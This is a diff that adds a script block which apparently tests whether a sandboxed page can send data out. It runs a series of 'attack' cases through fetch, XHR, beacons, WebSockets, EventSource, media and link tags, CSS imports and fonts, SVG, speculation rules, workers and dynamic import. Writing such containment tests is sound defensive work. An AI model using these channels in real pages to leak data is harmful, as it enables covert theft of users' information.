@@ -1,0 +1,59 @@
+<!-- Sends something out without leaving the page. -->
+<script>
+  {
+    const loads = (element) =>
+      new Promise((resolve) => {
+        element.onload = () => resolve("it loaded");
+        element.onerror = () => resolve("");
+      });
+    attack("fetch", async (url) => `status ${(await fetch(url("fetch"))).status}`);
+    attack("fetch, no-cors", async (url) => `a ${(await fetch(url("fetch-no-cors"), { mode: "no-cors" })).type} answer`);
+    attack("XMLHttpRequest", (url) => {
+      const request = new XMLHttpRequest();
+      request.open("POST", url("xhr"));
+      const done = loads(request);
+      request.send("data");
+      return done;
+    });
+    attack("beacon", (url) => {
+      navigator.sendBeacon(url("beacon"), "data");
+    });
+    attack("WebSocket", (url) => {
+      const socket = new WebSocket(url("websocket").replace("http", "ws"));
+      return new Promise((resolve) => {
+        socket.onopen = () => resolve("it opened");
+        socket.onerror = () => resolve("");
+      });
+    });
+    attack("EventSource", (url) => {
+      const source = new EventSource(url("eventsource"));
+      return new Promise((resolve) => {
+        source.onopen = () => resolve("it opened");
+        source.onerror = () => resolve("");
+      });
+    });
+    for (const [tag, field] of [["img", "src"], ["script", "src"], ["video", "src"], ["audio", "src"], ["embed", "src"], ["object", "data"]]) attack(tag, (url) => loads(add(tag, { [field]: url(tag) })));
+    for (const rel of ["stylesheet", "preconnect", "dns-prefetch", "prefetch", "preload", "modulepreload", "icon", "manifest"]) attack(`link ${rel}`, (url) => loads(add("link", { rel, as: "image", href: url(`link-${rel}`) })));
+    attack("style", (url) => {
+      add("style", { textContent: `@import "${url("import")}"; @font-face { font-family: out; src: url(${url("font")}); } h1 { font-family: out; background: url(${url("background")}); cursor: url(${url("cursor")}), auto; }` });
+    });
+    attack("svg image", (url) => {
+      add("div", { innerHTML: `<svg><image href="${url("svg-image")}"/><use href="${url("svg-use")}#x"/></svg>` });
+    });
+    attack("speculation rules", (url) => {
+      add("script", { type: "speculationrules", textContent: JSON.stringify({ prefetch: [{ urls: [url("speculation")], eagerness: "immediate" }], prerender: [{ urls: [url("prerender")], eagerness: "immediate" }] }) });
+    });
+    attack("worker", (url) => {
+      const worker = new Worker(URL.createObjectURL(new Blob([`fetch("${url("worker")}").then(() => postMessage("it sent"))`])));
+      return new Promise((resolve) => {
+        worker.onmessage = ({ data }) => resolve(data);
+        worker.onerror = () => resolve("");
+      });
+    });
+    attack("import", async (url) => {
+      await import(url("import-module"));
+      return "it loaded";
+    });
+    attack("bundled tool's file", async () => `status ${(await fetch(`${APP}/tools/cyberchef/index.html`)).status}`);
+  }
+</script>
